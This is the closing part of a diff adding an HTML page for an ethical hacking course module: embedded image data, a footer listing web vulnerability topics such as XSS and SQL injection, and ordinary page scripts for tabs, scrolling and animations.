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"/>
+</defs>
+</svg>
+      </div>
+      <div style="font-size:12px; color:var(--text-muted); margin-bottom:4px;">Ethical Hacking Series · Module 13</div>
+
+      <div class="footer-divider"></div>
+
+      <div class="footer-tagline">
+        KEEP LEARNING <span class="accent-text">KEEP HACKING</span> 🔐
+      </div>
+      <div class="footer-sub">
+        Every vulnerability is an opportunity — ethically!
+      </div>
+
+      <div class="footer-tags">
+        <span class="footer-tag">XSS</span>
+        <span class="footer-tag">SQLi</span>
+        <span class="footer-tag">LFI/RFI</span>
+        <span class="footer-tag">SSTI</span>
+        <span class="footer-tag">SSRF</span>
+        <span class="footer-tag">CSRF</span>
+        <span class="footer-tag">CMDi</span>
+      </div>
+
+      <div class="footer-copy">
+        © 2025 TuteDude Ethical Hacking Series · Educational Use Only · Authorized Testing Only
+      </div>
+    </div>
+  </footer>
+
+  <!-- SCROLL TO TOP BUTTON -->
+  <button class="scroll-top" id="scrollTopBtn" onclick="window.scrollTo({top:0,behavior:'smooth'})">↑</button>
+
+  <script>
+    // ── TAB SWITCHER ──
+    function switchTab(btn, paneId) {
+      const card = btn.closest('.card-body');
+      card.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+      card.querySelectorAll('.tab-pane').forEach(p => p.classList.remove('active'));
+      btn.classList.add('active');
+      document.getElementById(paneId).classList.add('active');
+    }
+
+    // ── STICKY HEADER TOC ACTIVE STATE ──
+    const sections = document.querySelectorAll('.vuln-card');
+    const tocPills = document.querySelectorAll('.toc-pill');
+    const sidebarLinks = document.querySelectorAll('.sidebar-link');
+
+    const observer = new IntersectionObserver(entries => {
+      entries.forEach(entry => {
+        if (entry.isIntersecting) {
+          const id = '#' + entry.target.id;
+          tocPills.forEach(p => p.classList.toggle('active', p.getAttribute('href') === id));
+          sidebarLinks.forEach(l => l.classList.toggle('active', l.getAttribute('href') === id));
+        }
+      });
+    }, { rootMargin: '-30% 0px -60% 0px' });
+
+    sections.forEach(s => observer.observe(s));
+
+    // ── FADE-IN ON SCROLL ──
+    const cards = document.querySelectorAll('.vuln-card');
+    cards.forEach((card, i) => {
+      card.style.opacity = '0';
+      card.style.transform = 'translateY(30px)';
+      card.style.transition = `opacity .6s cubic-bezier(.23,1,.32,1) ${i * .06}s, transform .6s cubic-bezier(.23,1,.32,1) ${i * .06}s`;
+    });
+
+    const cardObserver = new IntersectionObserver(entries => {
+      entries.forEach(entry => {
+        if (entry.isIntersecting) {
+          entry.target.style.opacity = '1';
+          entry.target.style.transform = 'translateY(0)';
+        }
+      });
+    }, { threshold: 0.04 });
+
+    cards.forEach(c => cardObserver.observe(c));
+
+    // ── READING PROGRESS BAR ──
+    const progressBar = document.getElementById('progressBar');
+    window.addEventListener('scroll', () => {
+      const scrollTop = window.scrollY;
+      const docHeight = document.documentElement.scrollHeight - window.innerHeight;
+      const progress = (scrollTop / docHeight) * 100;
+      progressBar.style.width = progress + '%';
+    });
+
+    // ── SCROLL TO TOP BUTTON ──
+    const scrollTopBtn = document.getElementById('scrollTopBtn');
+    window.addEventListener('scroll', () => {
+      scrollTopBtn.classList.toggle('visible', window.scrollY > 400);
+    });
+
+    // ── HERO STATS COUNTER ANIMATION ──
+    const statNums = document.querySelectorAll('.stat-num');
+    const statsObserver = new IntersectionObserver(entries => {
+      entries.forEach(entry => {
+        if (entry.isIntersecting) {
+          const el = entry.target;
+          const text = el.textContent;
+          const num = parseInt(text);
+          const suffix = text.replace(num, '');
+          let current = 0;
+          const increment = Math.max(1, Math.floor(num / 30));
+          const timer = setInterval(() => {
+            current += increment;
+            if (current >= num) {
+              current = num;
+              clearInterval(timer);
+            }
+            el.textContent = current + suffix;
+          }, 30);
+          statsObserver.unobserve(el);
+        }
+      });
+    }, { threshold: 0.5 });
+
+    statNums.forEach(s => statsObserver.observe(s));
+  </script>
+</body>
+
+</html>
